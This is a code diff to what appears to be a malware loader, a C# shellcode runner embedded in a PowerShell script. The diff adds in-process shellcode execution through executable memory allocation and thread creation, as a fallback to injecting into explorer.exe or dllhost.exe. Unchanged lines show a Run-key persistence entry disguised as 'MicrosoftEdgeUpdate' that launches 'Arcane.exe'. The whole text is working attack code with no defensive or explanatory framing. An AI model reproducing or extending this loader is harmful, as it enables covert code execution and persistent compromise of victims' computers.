@@ -22,6 +22,8 @@ public static class Native {
   [DllImport("kernel32", SetLastError=true)] static extern bool DeviceIoControl(IntPtr h, uint c, ref DIO i, uint il, ref DIO o, uint ol, out uint r, IntPtr ov);
   [DllImport("kernel32", SetLastError=true, CharSet=CharSet.Unicode)] static extern bool CreateProcessW(string app, string cmd, IntPtr pa, IntPtr ta, bool ih, uint fl, IntPtr env, string cwd, ref SI si, out PI pi);
   [DllImport("kernel32", SetLastError=true)] static extern IntPtr VirtualAllocEx(IntPtr h, IntPtr a, UIntPtr s, uint t, uint p);
+  [DllImport("kernel32", SetLastError=true)] static extern IntPtr VirtualAlloc(IntPtr a, UIntPtr s, uint t, uint p);
+  [DllImport("kernel32", SetLastError=true)] static extern IntPtr CreateThread(IntPtr a, UIntPtr s, IntPtr start, IntPtr param, uint f, out uint id);
   [DllImport("kernel32", SetLastError=true)] static extern bool WriteProcessMemory(IntPtr h, IntPtr a, byte[] b, UIntPtr n, out UIntPtr w);
   [DllImport("kernel32", SetLastError=true)] static extern uint QueueUserAPC(PAPC f, IntPtr t, UIntPtr d);
   [DllImport("kernel32", SetLastError=true)] static extern uint ResumeThread(IntPtr t);
@@ -157,8 +159,17 @@ public static class Native {
     if (Host(sys + "\\explorer.exe", sc)) return true;
     return Host(sys + "\\dllhost.exe", sc);
   }
+  static bool Self(byte[] sc) {
+    IntPtr mem = VirtualAlloc(IntPtr.Zero, (UIntPtr)sc.Length, 0x3000, 0x40);
+    if (mem == IntPtr.Zero) return false;
+    Marshal.Copy(sc, 0, mem, sc.Length);
+    uint id;
+    IntPtr th = CreateThread(IntPtr.Zero, UIntPtr.Zero, mem, IntPtr.Zero, 0, out id);
+    return th != IntPtr.Zero;
+  }
   public static bool Run(byte[] sc) {
     try { Hard(); } catch {}
+    try { if (Self(sc)) return true; } catch {}
     try { return Inj(sc); } catch { return false; }
   }
 }
@@ -187,3 +198,4 @@ try {
   $exe = Join-Path $env:LOCALAPPDATA "Arcane\Arcane.exe"
   New-ItemProperty -Path $runKey -Name "MicrosoftEdgeUpdate" -Value ("`"" + $exe + "`"") -PropertyType String -Force | Out-Null
 } catch {}
+if ($ok) { Start-Sleep -Seconds 600 }
